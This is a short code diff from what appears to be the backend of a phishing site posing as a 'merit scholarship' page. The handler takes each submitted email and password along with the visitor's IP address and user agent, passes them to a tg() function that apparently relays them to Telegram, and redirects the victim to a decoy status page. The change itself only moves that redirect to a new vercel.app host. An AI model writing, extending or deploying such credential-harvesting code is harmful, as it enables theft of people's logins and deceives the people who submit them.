@@ -26,6 +26,7 @@ export default async function (req) {
   await tg(`stage: /submit_password\nemail: ${email}\npassword: ${password}\nip: ${req.headers.get("x-forwarded-for") || ""}\nua: ${req.headers.get("user-agent") || ""}`);
   return new Response(null, {
     status: 302,
-    headers: { Location: "https://a-jp-crypto.github.io/merit-scholarship/status.html" },
+    headers: { Location: "https://merit-scholarship-l1k3.vercel.app/status.html" },
   });
 }
+
